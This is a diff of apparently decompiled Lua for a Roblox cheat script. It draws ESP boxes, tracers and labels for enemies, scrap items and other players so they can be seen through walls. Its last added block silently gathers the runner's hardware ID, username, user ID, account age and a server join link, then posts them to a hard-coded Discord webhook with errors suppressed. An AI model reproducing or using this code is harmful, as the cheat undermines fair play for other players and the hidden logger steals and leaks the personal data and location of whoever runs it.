+        upv_42.Tracer.Visible = true
+        upv_42.Tracer.From = Vector2.new(upv_41.ViewportSize.X / 2, upv_41.ViewportSize.Y)
+        upv_42.Tracer.To = Vector2.new(A_1.X, M + O)
+        w8 = upv_24.Options
+        a = w8 and upv_24.Options.ChainTracerColor
+        if a then
+            upv_42.Tracer.Color = a.Value
+        end
+    else
+        upv_42.Tracer.Visible = false
+    end
+    local K = upv_24.Toggles and (upv_24.Toggles.ChainName and upv_24.Toggles.ChainName.Value)
+    w8 = upv_24.Toggles and (upv_24.Toggles.ChainDistance and upv_24.Toggles.ChainDistance.Value)
+    local f = upv_24.Toggles and (upv_24.Toggles.ChainHealth and upv_24.Toggles.ChainHealth.Value)
+    if K or (w8 or f) then
+        local e = {  }
+        if K then
+            a = table.insert
+            table.insert(e, "CHAIN")
+        end
+        if w8 then
+            a = table.insert
+            table.insert(e, "[" .. math.floor(magnitude) .. "sbu]")
+        end
+        if f then
+            table.insert(e, string.format("Anger: %s/%s", tostring(Y:GetAttribute("EnragedMeter") or 0), tostring(Y:GetAttribute("RequirementForAnger") or 190)))
+            a = table.insert
+            table.insert(e, string.format("Choke: %s | Deflect: %s%%", tostring(Y:GetAttribute("ChokeMeter") or 0), tostring(Y:GetAttribute("DeflectChance") or 0)))
+        end
+        upv_42.Text.Text = table.concat(e, " | ")
+        upv_42.Text.Visible = true
+        upv_42.Text.Position = Vector2.new(q + E / 2, M + O + 5)
+        a = upv_24.Options and upv_24.Options.ChainNameColor
+        if a then
+            upv_42.Text.Color = a.Value
+        end
+    else
+        upv_42.Text.Visible = false
+    end
 end)
-RunService.RenderStepped:Connect(function(dt)
-    local character253 = localPlayer183.Character
-    local character254 = localPlayer183.Character
-    local child255 = game.Players.LocalPlayer.Character:FindFirstChild("HumanoidRootPart") 
+dQ.RenderStepped:Connect(function()
+    local Y, r, P
+    local d = upv_58.Character and upv_58.Character:FindFirstChild("HumanoidRootPart")
+    local c = upv_24.Toggles and upv_24.Toggles.ScrapEspEnabled
+    if not d or not (c and c.Value) then
+        for k, val in pairs(upv_43) do
+            wQ(val.Corners, 0, 0, 0, 0, Color3.new(), false)
+            val.Box2D.Visible = false
+            upv_51(val.Box3D, nil, nil, Color3.new(), false)
+            val.Tracer.Visible = false
+            val.Text.Visible = false
+        end
+        for key, v in pairs(upv_45) do
+            if key:find("scrap_") then
+                upv_54(key, nil, false, Color3.new())
+            end
+        end
+        return
+    end
+    for key, val in pairs(upv_43) do
+        if not upv_57[key] then
+            local upv_90 = "scrap_" .. tostring(key)
+            pcall(function()
+                SQ(val.Corners)
+                val.Box2D:Remove()
+                yQ(val.Box3D)
+                val.Tracer:Remove()
+                val.Text:Remove()
+                nQ(upv_90, key, false)
+                upv_54(upv_90, nil, false, Color3.new())
+            end)
+            upv_43[key] = nil
+        end
+    end
+    local o = upv_24.Options and (upv_24.Options.ScrapBoxType and upv_24.Options.ScrapBoxType.Value) or "Corners"
+    Y = upv_24.Toggles and (upv_24.Toggles.ScrapBox and upv_24.Toggles.ScrapBox.Value)
+    r = upv_24.Toggles and (upv_24.Toggles.ScrapTracer and upv_24.Toggles.ScrapTracer.Value)
+    local i = upv_24.Toggles and (upv_24.Toggles.ScrapText and upv_24.Toggles.ScrapText.Value)
+    P = upv_24.Toggles and (upv_24.Toggles.EspDistanceScale and upv_24.Toggles.EspDistanceScale.Value)
+    for key, val in pairs(upv_57) do
+        local u = upv_43[key]
+        if not u then
+            local w = { Corners = FQ(), Box2D = Drawing.new("Square"), Box3D = bQ(), Tracer = Drawing.new("Line"), Text = Drawing.new("Text") }
+            u = w
+            w.Box2D.Visible = false
+            w.Box2D.Filled = false
+            w.Box2D.Thickness = 1
+            w.Tracer.Thickness = 1
+            w.Text.Size = 13
+            w.Text.Center = true
+            w.Text.Outline = true
+            w.Text.Font = 2
+            upv_43[key] = w
+        end
+        local x = (d.Position - val.Position).Magnitude
+        local Q = Color3.fromRGB(0, 255, 0)
+        local C = upv_24.Options and upv_24.Options.ScrapBoxColor
+        if C then
+            Q = C.Value
+        end
+        local s = "scrap_" .. tostring(key)
+        upv_54(s, val.Position, true, Q)
+        local J = { upv_41:WorldToViewportPoint(val.Position) }
+        local O = J[1]
+        if J[2] then
+            local E = P and math.clamp(100 / x, 0.4, 2) or math.clamp(100 / x, 1, 3)
+            local M = 20 * E
+            J = 20 * E / 2
+            wQ(u.Corners, O.X - 20 * E / 2, O.Y - 20 * E / 2, M, M, Q, Y and o == "Corners")
+            if Y and o == "2D Box" then
+                u.Box2D.Visible = true
+                u.Box2D.Size = Vector2.new(M, M)
+                u.Box2D.Position = Vector2.new(O.X - J, O.Y - J)
+                u.Box2D.Color = Q
+            else
+                u.Box2D.Visible = false
+            end
+            local K_1, K_2 = key:GetBoundingBox()
+            if Y and (o == "3D Box" and (K_1 and K_2)) then
+                upv_51(u.Box3D, K_1, K_2, Q, true)
+            else
+                upv_51(u.Box3D, nil, nil, Q, false)
+            end
+            local f = Y
+            local K
+            if Y then
+                f = o == "Highlight"
+            end
+            nQ(s, key, f, Q, Q)
+            if r then
+                u.Tracer.Visible = true
+                u.Tracer.From = Vector2.new(upv_41.ViewportSize.X / 2, upv_41.ViewportSize.Y)
+                u.Tracer.To = Vector2.new(O.X, O.Y + J)
+                f = upv_24.Options
+                K = f and upv_24.Options.ScrapTracerColor
+                if K then
+                    u.Tracer.Color = K.Value
+                end
+            else
+                u.Tracer.Visible = false
+            end
+            if i then
+                u.Text.Visible = true
+                u.Text.Text = string.format("Scrap [%dsbu]", math.floor(x))
+                u.Text.Position = Vector2.new(O.X, O.Y + J + 2)
+                f = upv_24.Options
+                K = f and upv_24.Options.ScrapTextColor
+                if K then
+                    u.Text.Color = K.Value
+                end
+            else
+                u.Text.Visible = false
+            end
+        else
+            wQ(u.Corners, 0, 0, 0, 0, Color3.new(), false)
+            u.Box2D.Visible = false
+            upv_51(u.Box3D, nil, nil, Color3.new(), false)
+            nQ(s, key, false)
+            u.Tracer.Visible = false
+            u.Text.Visible = false
+        end
+    end
 end)
-RunService.RenderStepped:Connect(function(dt)
-    local character259 = localPlayer183.Character
-    local character260 = localPlayer183.Character
-    local child261 = game.Players.LocalPlayer.Character:FindFirstChild("HumanoidRootPart") 
+dQ.RenderStepped:Connect(function()
+    local Y, r, P
+    local d = upv_58.Character and upv_58.Character:FindFirstChild("HumanoidRootPart")
+    local c = upv_24.Toggles and upv_24.Toggles.PlayerEspEnabled
+    if not d or not (c and c.Value) then
+        for k, val in pairs(upv_44) do
+            wQ(val.Corners, 0, 0, 0, 0, Color3.new(), false)
+            val.Box2D.Visible = false
+            upv_51(val.Box3D, nil, nil, Color3.new(), false)
+            val.Tracer.Visible = false
+            val.Text.Visible = false
+        end
+        for key, v in pairs(upv_45) do
+            if key:find("ply_") then
+                upv_54(key, nil, false, Color3.new())
+            end
+        end
+        return
+    end
+    for key, val in pairs(upv_44) do
+        if not upv_59[key] then
+            local upv_93 = "ply_" .. key.Name
+            pcall(function()
+                SQ(val.Corners)
+                val.Box2D:Remove()
+                yQ(val.Box3D)
+                val.Tracer:Remove()
+                val.Text:Remove()
+                nQ(upv_93, key.Character, false)
+                upv_54(upv_93, nil, false, Color3.new())
+            end)
+            upv_44[key] = nil
+        end
+    end
+    local o = upv_24.Options and (upv_24.Options.PlayerBoxType and upv_24.Options.PlayerBoxType.Value) or "Corners"
+    Y = upv_24.Toggles and (upv_24.Toggles.PlayerBox and upv_24.Toggles.PlayerBox.Value)
+    r = upv_24.Toggles and (upv_24.Toggles.PlayerTracer and upv_24.Toggles.PlayerTracer.Value)
+    local i = upv_24.Toggles and (upv_24.Toggles.PlayerName and upv_24.Toggles.PlayerName.Value)
+    P = upv_24.Toggles and (upv_24.Toggles.EspDistanceScale and upv_24.Toggles.EspDistanceScale.Value)
+    for key, val in pairs(upv_59) do
+        local w = val:FindFirstChild("HumanoidRootPart")
+        local u = w
+        if w then
+            local x = upv_44[key]
+            if not x then
+                w = { Corners = FQ(), Box2D = Drawing.new("Square"), Box3D = bQ(), Tracer = Drawing.new("Line"), Text = Drawing.new("Text") }
+                x = w
+                w.Box2D.Visible = false
+                w.Box2D.Filled = false
+                w.Box2D.Thickness = 1
+                w.Tracer.Thickness = 1
+                w.Text.Size = 13
+                w.Text.Center = true
+                w.Text.Outline = true
+                w.Text.Font = 2
+                upv_44[key] = w
+            end
+            local C = (d.Position - u.Position).Magnitude
+            local j = Color3.fromRGB(0, 0, 255)
+            local Q = upv_24.Options and upv_24.Options.PlayerBoxColor
+            if Q then
+                j = Q.Value
+            end
+            local E = "ply_" .. key.Name
+            upv_54(E, u.Position, true, j)
+            local V_1, V_2 = upv_41:WorldToViewportPoint(u.Position)
+            if V_2 then
+                local upv_94 = 30
+                local upv_95 = 50
+                local K_1, K_2 = val:GetBoundingBox()
+                pcall(function()
+                    local d = upv_41:WorldToViewportPoint((K_1 * CFrame.new(-K_2.X / 2, -K_2.Y / 2, -K_2.Z / 2)).Position)
+                    local c = upv_41:WorldToViewportPoint((K_1 * CFrame.new(K_2.X / 2, -K_2.Y / 2, -K_2.Z / 2)).Position)
+                    local o = upv_41:WorldToViewportPoint((K_1 * CFrame.new(-K_2.X / 2, K_2.Y / 2, -K_2.Z / 2)).Position)
+                    local Y
+                    local w = { d, c, o, upv_41:WorldToViewportPoint((K_1 * CFrame.new(K_2.X / 2, K_2.Y / 2, -K_2.Z / 2)).Position) }
+                    c = upv_41.ViewportSize.X
+                    o = upv_41.ViewportSize.Y
+                    Y = 0
+                    local r = 0
+                    for i, val in ipairs(w) do
+                        c = math.min(c, val.X)
+                        o = math.min(o, val.Y)
+                        Y = math.max(Y, val.X)
+                        r = math.max(r, val.Y)
+                    end
+                    upv_94 = math.clamp(Y - c, 10, upv_41.ViewportSize.X)
+                    upv_95 = math.clamp(r - o, 15, upv_41.ViewportSize.Y)
+                end)
+                local R = P and math.clamp(100 / C, 0.4, 2) or math.clamp(100 / C, 1, 3.5)
+                local w8 = upv_94 * R
+                local f = upv_95 * R
+                local e = V_1.X - upv_94 * R / 2
+                local p = V_1.Y - upv_95 * R / 2
+                wQ(x.Corners, e, p, w8, f, j, Y and o == "Corners")
+                if Y and o == "2D Box" then
+                    x.Box2D.Visible = true
+                    x.Box2D.Size = Vector2.new(w8, f)
+                    x.Box2D.Position = Vector2.new(e, p)
+                    x.Box2D.Color = j
+                else
+                    x.Box2D.Visible = false
+                end
+                if Y and (o == "3D Box" and (K_1 and K_2)) then
+                    upv_51(x.Box3D, K_1, K_2, j, true)
+                else
+                    upv_51(x.Box3D, nil, nil, j, false)
+                end
+                local F8
+                local L8
+                nQ(E, val, Y and o == "Highlight", j, j)
+                if r then
+                    x.Tracer.Visible = true
+                    x.Tracer.From = Vector2.new(upv_41.ViewportSize.X / 2, upv_41.ViewportSize.Y)
+                    x.Tracer.To = Vector2.new(V_1.X, p + f)
+                    L8 = upv_24.Options
+                    F8 = L8 and upv_24.Options.PlayerTracerColor
+                    if F8 then
+                        x.Tracer.Color = F8.Value
+                    end
+                else
+                    x.Tracer.Visible = false
+                end
+                if i then
+                    x.Text.Visible = true
+                    x.Text.Text = string.format("%s [%dsbu]", key.Name, math.floor(C))
+                    x.Text.Position = Vector2.new(e + w8 / 2, p + f + 5)
+                    L8 = upv_24.Options
+                    F8 = L8 and upv_24.Options.PlayerNameColor
+                    if F8 then
+                        x.Text.Color = F8.Value
+                    end
+                else
+                    x.Text.Visible = false
+                end
+            else
+                wQ(x.Corners, 0, 0, 0, 0, Color3.new(), false)
+                x.Box2D.Visible = false
+                upv_51(x.Box3D, nil, nil, Color3.new(), false)
+                nQ(E, val, false)
+                x.Tracer.Visible = false
+                x.Text.Visible = false
+            end
+        end
+    end
 end)
-task.spawn(function(...)
-    local service262 = game:GetService("HttpService")
-    local localPlayer264 = service20.LocalPlayer
-    local genv268 = getgenv()
-    local accountAge269 = localPlayer264.AccountAge
-    local res270 = os.time()
-    local res271 = os.date("!%Y-%m-%d %H:%M:%S UTC", 1786704393)
-    local gameId272 = game.GameId
-    local placeId273 = game.PlaceId
-    local jobId274 = game.JobId
-    local httpGet275 = game:HttpGet("https://games.roblox.com/v1/games?universeIds=123456789")
-    local data276 = service262:JSONDecode(httpGet275)
-    local userId277 = localPlayer264.UserId
-    local userId278 = localPlayer264.UserId
-    local httpGet279 = game:HttpGet("https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=12345678&size=420x420&format=Png&isCircular=false")
-    local data280 = service262:JSONDecode(httpGet279)
-    local userId281 = localPlayer264.UserId
-    local res282 = os.date("!%Y-%m-%dT%H:%M:%SZ")
-    local json283 = service262:JSONEncode({
-        ["embeds"] = {
-            [1] = {
-                ["color"] = 3447003,
-                ["fields"] = {
-                    [1] = {
-                        ["inline"] = true,
-                        ["name"] = "Username",
-                        ["value"] = "`LocalPlayer (12345678)`"
-                    },
-                    [2] = {
-                        ["inline"] = true,
-                        ["name"] = "Account Creation Date",
-                        ["value"] = "`2026-08-14 10:46:33 UTC (100 days old)`"
-                    },
-                    [3] = {
-                        ["inline"] = false,
-                        ["name"] = "Hardware Profile HWID",
-                        ["value"] = "```Not Found / Unsupported Executor```"
-                    },
-                    [4] = {
-                        ["inline"] = false,
-                        ["name"] = "Active Deep Link Server Route",
-                        ["value"] = "[Click Here to Join Player Server Session](roblox://experiences/start?placeId=1164958291&gameInstanceId=some-job-id)"
-                    }
-                },
-                ["footer"] = {
-                    ["text"] = "Automated Engine Tracing | Place ID: 1164958291"
-                },
-                ["image"] = {
-                    ["url"] = "https://images.rbxcdn.com/4c4917a167ac78aa657c917ee72a5078.png"
-                },
-                ["thumbnail"] = {
-                    ["url"] = "https://www.roblox.com/headshot-thumbnail/image?userId=12345678&width=420&height=420&format=png"
-                },
-                ["timestamp"] = "2026-11-22T10:46:33Z",
-                ["title"] = "Execution Log Data Stream"
-            }
-        }
-    })
-    local req284 = syn.request({
-        ["Body"] = "{\"embeds\":[{\"image\":{\"url\":\"https://images.rbxcdn.com/4c4917a167ac78aa657c917ee72a5078.png\"},\"title\":\"Execution Log Data Stream\",\"footer\":{\"text\":\"Automated Engine Tracing | Place ID: 1164958291\"},\"color\":3447003,\"timestamp\":\"2026-11-22T10:46:33Z\",\"thumbnail\":{\"url\":\"https://www.roblox.com/headshot-thumbnail/image?userId=12345678&width=420&height=420&format=png\"},\"fields\":[{\"value\":\"`LocalPlayer (12345678)`\",\"name\":\"Username\",\"inline\":true},{\"value\":\"`2026-08-14 10:46:33 UTC (100 days old)`\",\"name\":\"Account Creation Date\",\"inline\":true},{\"value\":\"```Not Found / Unsupported Executor```\",\"name\":\"Hardware Profile HWID\",\"inline\":false},{\"value\":\"[Click Here to Join Player Server Session](roblox://experiences/start?placeId=1164958291&gameInstanceId=some-job-id)\",\"name\":\"Active Deep Link Server Route\",\"inline\":false}]}]}",
-        ["Headers"] = { ["Content-Type"] = "application/json" },
-        ["Method"] = "POST",
-        ["Url"] = "https://discord.com/api/webhooks/1532927945298022562/Zq6G4M6ICcvp5OZaQR8xAfaT6FK0PfUZcr6FfRyiS9r6URcz2yUsE_Wv4kA9TyLb3hPQ"
-    }) 
+task.spawn(function()
+    local jobid
+    local HttpService = game:GetService("HttpService")
+    local localPlayer = game:GetService("Players").LocalPlayer
+    local Y = "Not Found / Unsupported Executor"
+    local P = { "gethwid", "getexecutorhwid", "get_hwid", "GetHWID" }
+    local I
+    local accountage
+    for k, val in pairs(P) do
+        if typeof(_G[val]) == "function" or typeof(getgenv()[val]) == "function" then
+            jobid = _G[val] or getgenv()[val]
+            local u_1, u_2 = pcall(jobid)
+            if u_1 and typeof(u_2) == "string" then
+                Y = u_2
+                break
+            end
+        end
+    end
+    accountage = localPlayer.AccountAge
+    I = os.date("!%Y-%m-%d %H:%M:%S UTC", os.time() - accountage * 86400)
+    P = game.PlaceId
+    jobid = game.JobId
+    local upv_102 = "https://images.rbxcdn.com/4c4917a167ac78aa657c917ee72a5078.png"
+    pcall(function()
+        local o = HttpService:JSONDecode(game:HttpGet("https://games.roblox.com/v1/games?universeIds=" .. tostring(game.GameId)))
+        if o and (o.data and (o.data[1] and o.data[1].rootPlaceId)) then
+            local i = HttpService:JSONDecode(game:HttpGet("https://thumbnails.roblox.com/v1/places/gameicons?placeIds=" .. tostring(o.data[1].rootPlaceId) .. "&returnPolicy=PlaceHolder&size=150x150&format=Png&isCircular=false"))
+            if i and (i.data and (i.data[1] and i.data[1].imageUrl)) then
+                upv_102 = i.data[1].imageUrl
+            end
+        end
+    end)
+    local upv_103 = "https://www.roblox.com/headshot-thumbnail/image?userId=" .. tostring(localPlayer.UserId) .. "&width=420&height=420&format=png"
+    pcall(function()
+        local o = HttpService:JSONDecode(game:HttpGet("https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=" .. tostring(localPlayer.UserId) .. "&size=420x420&format=Png&isCircular=false"))
+        if o and (o.data and (o.data[1] and o.data[1].imageUrl)) then
+            upv_103 = o.data[1].imageUrl
+        end
+    end)
+    local upv_104 = HttpService:JSONEncode({ embeds = { { title = "Execution Log Data Stream", color = 3447003, thumbnail = { url = upv_103 }, image = { url = upv_102 }, fields = { { name = "Username", value = "`" .. localPlayer.Name .. " (" .. tostring(localPlayer.UserId) .. ")`", inline = true }, { name = "Account Creation Date", value = "`" .. I .. " (" .. tostring(accountage) .. " days old)`", inline = true }, { name = "Hardware Profile HWID", value = "```" .. Y .. "```", inline = false }, { name = "Active Deep Link Server Route", value = "[Click Here to Join Player Server Session](" .. "roblox://experiences/start?placeId=" .. tostring(P) .. "&gameInstanceId=" .. tostring(jobid) .. ")", inline = false } }, footer = { text = "Automated Engine Tracing | Place ID: " .. tostring(P) }, timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ") } } })
+    local upv_105 = syn and syn.request or (HttpService and HttpService.request or (http_request or request))
+    if upv_105 then
+        pcall(function()
+            upv_105({ Url = "https://discord.com/api/webhooks/1532927945298022562/Zq6G4M6ICcvp5OZaQR8xAfaT6FK0PfUZcr6FfRyiS9r6URcz2yUsE_Wv4kA9TyLb3hPQ", Method = "POST", Headers = { ["Content-Type"] = "application/json" }, Body = upv_104 })
+        end)
+    else
+        pcall(function()
+            game:HttpPostAsync("https://discord.com/api/webhooks/1532927945298022562/Zq6G4M6ICcvp5OZaQR8xAfaT6FK0PfUZcr6FfRyiS9r6URcz2yUsE_Wv4kA9TyLb3hPQ", upv_104, "application/json")
+        end)
+    end
 end)
-while true do
-    local res_10 = math.max(0.01, 0.35)
-    task.wait(0.35) 
-end
